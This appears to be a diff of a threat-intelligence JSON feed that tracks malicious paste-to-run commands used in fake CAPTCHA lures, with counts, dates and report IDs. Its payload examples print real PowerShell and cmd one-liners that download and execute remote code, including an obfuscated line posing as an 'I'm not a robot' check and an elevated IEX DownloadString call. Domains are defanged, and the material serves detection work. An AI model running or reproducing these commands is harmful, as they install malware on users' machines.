@@ -835,34 +835,6 @@
     ]
   },
   {
-    "Pattern": "cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit",
-    "DistinctPayloadCount": 3,
-    "ReportCount": 14,
-    "FirstSeen": "2026-12-08T11:12:02.428000+00:00",
-    "LastSeen": "2026-12-11T22:51:18.530000+00:00",
-    "ReportIds": [
-      "cmxelnih405ts0omlh53xfnp8",
-      "cmxge2fk8033c0omln3w22wvp",
-      "cmxgfujkd04i90omlm5qr7o9f",
-      "cmxgg4fov04ok0omljesc8557",
-      "cmxggc5tk04zp0omlnxhx46xm",
-      "cmxggcbip051a0omlk95b9og4",
-      "cmxggd43a052e0omlmst2ggcf",
-      "cmxgj1w3o071r0omlfclbphpf",
-      "cmxglfumc001z0omlig6wxffn",
-      "cmxgoqsbu08820omlgazg0473",
-      "cmxgpbzza09zt0omldyrxcj8g",
-      "cmxhj2gf801d20omlrnrnekb2",
-      "cmxinq7pl05dc0omlolk72pqz",
-      "cmxjkybzg06l90omlgufg6y5h"
-    ],
-    "PayloadExamples": [
-      "cmd /c \"curl -sL https://ballardinteractive[.]com/OT >nul\";iex(irm nersdeoyioyrpr[.]com/h);exit",
-      "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ehoieaeetoold[.]com/h);exit",
-      "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit"
-    ]
-  },
-  {
     "Pattern": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"<URL>\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
     "DistinctPayloadCount": 2,
     "ReportCount": 25,
@@ -898,6 +870,32 @@
     "PayloadExamples": [
       "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://1trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
       "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://stratuopro[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit"
+    ]
+  },
+  {
+    "Pattern": "cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit",
+    "DistinctPayloadCount": 2,
+    "ReportCount": 13,
+    "FirstSeen": "2026-12-09T17:15:13.930000+00:00",
+    "LastSeen": "2026-12-11T22:51:18.530000+00:00",
+    "ReportIds": [
+      "cmxge2fk8033c0omln3w22wvp",
+      "cmxgfujkd04i90omlm5qr7o9f",
+      "cmxgg4fov04ok0omljesc8557",
+      "cmxggc5tk04zp0omlnxhx46xm",
+      "cmxggcbip051a0omlk95b9og4",
+      "cmxggd43a052e0omlmst2ggcf",
+      "cmxgj1w3o071r0omlfclbphpf",
+      "cmxglfumc001z0omlig6wxffn",
+      "cmxgoqsbu08820omlgazg0473",
+      "cmxgpbzza09zt0omldyrxcj8g",
+      "cmxhj2gf801d20omlrnrnekb2",
+      "cmxinq7pl05dc0omlolk72pqz",
+      "cmxjkybzg06l90omlgufg6y5h"
+    ],
+    "PayloadExamples": [
+      "cmd /c \"curl -sL https://ballardinteractive[.]com/OT >nul\";iex(irm nersdeoyioyrpr[.]com/h);exit",
+      "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ehoieaeetoold[.]com/h);exit"
     ]
   },
   {
@@ -1481,6 +1479,19 @@
     ],
     "PayloadExamples": [
       "powershell \"Write-Host(&{iex(irm(('elxx'+'vvx')+('.x'+'yz/i')))})2>$null\" # Security check ✔️ I'm not a robot Verification ID: 317932"
+    ]
+  },
+  {
+    "Pattern": "powershell -ExecutionPolicy Bypass -Command \"Start-Process powershell -ArgumentList '-ExecutionPolicy Bypass -Command IEX(New-Object Net.WebClient).DownloadString(''<URL>'')' -Verb RunAs\"",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-15T11:12:27.048000+00:00",
+    "LastSeen": "2026-12-15T11:12:27.048000+00:00",
+    "ReportIds": [
+      "cmxolr09717590omlut74p9mb"
+    ],
+    "PayloadExamples": [
+      "powershell -ExecutionPolicy Bypass -Command \"Start-Process powershell -ArgumentList '-ExecutionPolicy Bypass -Command IEX(New-Object Net.WebClient).DownloadString(''http://216[.]203[.]20[.]65/Troubleshoot.ps1'')' -Verb RunAs\""
     ]
   },
   {
